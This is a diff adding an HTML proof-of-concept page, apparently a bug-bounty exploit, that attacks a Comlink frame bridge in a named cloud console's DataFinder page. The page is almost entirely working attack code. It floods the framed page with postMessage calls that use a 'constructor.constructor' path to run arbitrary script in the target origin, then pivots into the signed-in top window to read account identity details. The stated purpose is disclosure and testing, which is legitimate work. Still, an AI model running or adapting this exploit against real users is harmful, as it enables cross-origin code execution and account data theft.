@@ -1,0 +1,51 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>DataFinder Comlink bridge PoC</title>
+<h3>DataFinder frame bridge runs code from any origin</h3>
+<p>Security test page. Uses only the tester's own account. Nothing is stored or sent anywhere.</p>
+<button id="run" style="font-size:20px;padding:10px 24px">run</button>
+<pre id="log"></pre>
+<script>
+var q = new URLSearchParams(location.search);
+var HOST = q.get('host') === 'console' ? 'console.byteplus.com' : 'console-embedded.byteplus.com';
+var T = 'https://' + HOST;
+var t0 = Date.now();
+function log(s) { document.getElementById('log').textContent += ((Date.now() - t0) / 1000).toFixed(2) + 's  ' + s + '\n'; }
+
+// Runs in the signed-in top-level window of the target.
+var TOP = "fetch('/signin/status/identity').then(function(r){return r.json()}).then(function(j){" +
+  "var i=(j.Result||{});alert(document.domain+'\\nAccountId: '+i.AccountId+'\\nIdentityName: '+i.IdentityName+'\\nTrn: '+i.Trn)})";
+// Runs in the framed DataFinder page, then moves to the top-level window of the same origin.
+var CODE = "parent.postMessage({ran:document.domain,href:location.href},'*');" +
+  "var n=0,t=setInterval(go,100);function go(){try{var w=top.opener;if(w.document.readyState==='complete'&&w.location.host===location.host){" +
+  "clearInterval(t);w.setTimeout(" + JSON.stringify(TOP) + ",0);parent.postMessage({moved:w.location.href},'*')}}catch(e){if(n++<1)parent.postMessage({wait:String(e)},'*')}}go();";
+
+if (q.get('helper')) {
+  document.getElementById('run').remove();
+  log('attacker origin ' + location.origin + ', target ' + T);
+  var f = document.createElement('iframe'), sent = 0, done = false;
+  f.style.cssText = 'width:900px;height:500px';
+  addEventListener('message', function (e) {
+    if (e.source !== f.contentWindow || !e.data) return;
+    if (e.data.id === 'zq1' && e.data.name === 'proxy' && !done) {
+      done = true;
+      log('reply from ' + e.origin + ' after ' + sent + ' messages: {type:' + e.data.type + ',name:' + e.data.name + ',value:' + e.data.value + '}');
+      e.data.value.postMessage({ id: 'zq2', type: 'APPLY', path: [], argumentList: [] });
+    } else if (e.data.ran || e.data.moved || e.data.wait) log('from ' + e.origin + ': ' + JSON.stringify(e.data));
+  });
+  // A worker keeps the timer exact in a background tab.
+  var w = new Worker(URL.createObjectURL(new Blob(['setInterval(function(){postMessage(1)},20)'])));
+  w.onmessage = function () {
+    if (done || !f.contentWindow) return;
+    sent++;
+    f.contentWindow.postMessage({ id: 'zq1', type: 'CONSTRUCT', path: ['constructor', 'constructor'], argumentList: [{ type: 'RAW', value: CODE }] }, '*');
+  };
+  setTimeout(function () { f.src = T + '/datafinder'; document.body.appendChild(f); log('frame ' + f.src); }, 5000);
+} else {
+  document.getElementById('run').onclick = function () {
+    window.open(location.pathname + '?helper=1&host=' + (q.get('host') || ''), 'zqhelper');
+    location.href = T + '/home';
+  };
+}
+</script>
